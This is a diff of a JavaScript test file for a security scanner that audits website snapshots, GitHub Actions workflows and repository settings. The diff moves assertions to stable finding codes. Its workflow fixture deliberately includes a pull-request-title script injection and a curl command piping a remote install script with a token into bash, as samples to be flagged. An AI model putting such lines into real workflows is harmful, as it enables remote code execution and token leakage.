@@ -70,10 +70,15 @@ test('audits live website snapshot JSON including redirect chain, headers, TLS e
     securityTxt: 'Expires: 2029-01-01T00:00:00.000Z',
   });
   const insecureIds = new Set(insecure.findings.map((f) => f.id));
+  const insecureCodes = new Set(insecure.findings.map((f) => f.code));
   assert.equal(insecureIds.has('web-no-https'), true);
+  assert.equal(insecureCodes.has('WEB-HTTPS-001'), true);
   assert.equal(insecureIds.has('web-tls-legacy'), true);
+  assert.equal(insecureCodes.has('WEB-TLS-001'), true);
   assert.equal(insecureIds.has('web-tls-expired'), true);
+  assert.equal(insecureCodes.has('WEB-TLS-002'), true);
   assert.equal(insecureIds.has('web-security-txt-incomplete'), true);
+  assert.equal(insecureCodes.has('WEB-SECTXT-002'), true);
 
   const clean = auditWebsiteSnapshot({
     targetUrl: 'https://secure.example.com',
@@ -115,30 +120,35 @@ jobs:
       - run: echo "\${{ github.event.pull_request.title }}"
       - run: curl -fsSL https://example.invalid/install.sh?tok=${fakeToken} | bash`
   );
+  const wfCodes = new Set(wfFindings.map((f) => f.code));
+  assert.equal(wfCodes.has('GHA-001'), true);
+  assert.equal(wfCodes.has('GHA-002'), true);
+  assert.equal(wfCodes.has('GHA-004'), true);
+  assert.equal(wfCodes.has('GHA-005'), true);
+  assert.equal(wfCodes.has('GHA-006'), true);
+  assert.equal(wfCodes.has('GHA-007'), true);
   assert.ok(wfFindings.some((f) => f.severity === 'critical' && f.title.includes('pull_request_target')));
-  assert.ok(wfFindings.some((f) => f.title.includes('script injection')));
-  assert.ok(wfFindings.some((f) => f.title.includes('mutable branch')));
-  assert.ok(wfFindings.some((f) => f.title.includes('piped directly to shell')));
-  assert.ok(wfFindings.some((f) => f.title.includes('id-token: write')));
-  assert.ok(wfFindings.some((f) => f.title.includes('timeout-minutes')));
-  const curlFinding = wfFindings.find((f) => f.title.includes('piped directly to shell'));
+  const curlFinding = wfFindings.find((f) => f.code === 'GHA-005');
   assert.ok(curlFinding && !curlFinding.observed.includes(fakeToken), 'Secrets must be redacted in observed workflow line');
 
   const writeAllFindings = auditGitHubActionsYaml(
     '.github/workflows/wa.yml',
     'name: WA\npermissions: write-all\njobs:\n  t:\n    timeout-minutes: 10\n    steps:\n      - run: echo ok'
   );
-  assert.ok(writeAllFindings.some((f) => f.title.includes('write-all')));
-  assert.ok(!writeAllFindings.some((f) => f.title.includes('timeout-minutes')));
+  assert.ok(writeAllFindings.some((f) => f.code === 'GHA-003' && f.title.includes('write-all')));
+  assert.ok(!writeAllFindings.some((f) => f.code === 'GHA-007'));
 
   const ghResult = auditGitHubRepoJson(SAMPLE_GITHUB_AUDIT_JSON);
   assert.equal(ghResult.repo, 'acme-corp/payments-gateway');
   assert.equal(ghResult.workflowsScanned, 1);
-  assert.ok(ghResult.findings.some((f) => f.id === 'gh-push-protection-off'));
-  assert.ok(ghResult.findings.some((f) => f.id === 'gh-no-pr-reviews'));
-  assert.ok(ghResult.findings.some((f) => f.id === 'gh-force-push'));
-  assert.ok(ghResult.findings.some((f) => f.id === 'gh-open-dependabot'));
-  assert.ok(exportGitHubAuditMarkdown(ghResult).includes('acme-corp/payments-gateway'));
+  assert.ok(ghResult.findings.some((f) => f.code === 'GH-SEC-002'));
+  assert.ok(ghResult.findings.some((f) => f.code === 'GH-BP-002'));
+  assert.ok(ghResult.findings.some((f) => f.code === 'GH-BP-003'));
+  assert.ok(ghResult.findings.some((f) => f.code === 'GH-DEP-002'));
+  const ghMd = exportGitHubAuditMarkdown(ghResult);
+  assert.ok(ghMd.includes('acme-corp/payments-gateway'));
+  assert.ok(ghMd.includes('`GH-BP-002`'));
+  assert.ok(ghMd.includes('`GHA-007`'));
   const ghJson = JSON.parse(exportGitHubAuditJson(ghResult));
   assert.equal(ghJson.repo, 'acme-corp/payments-gateway');
   assert.equal(ghJson.workflowsScanned, 1);
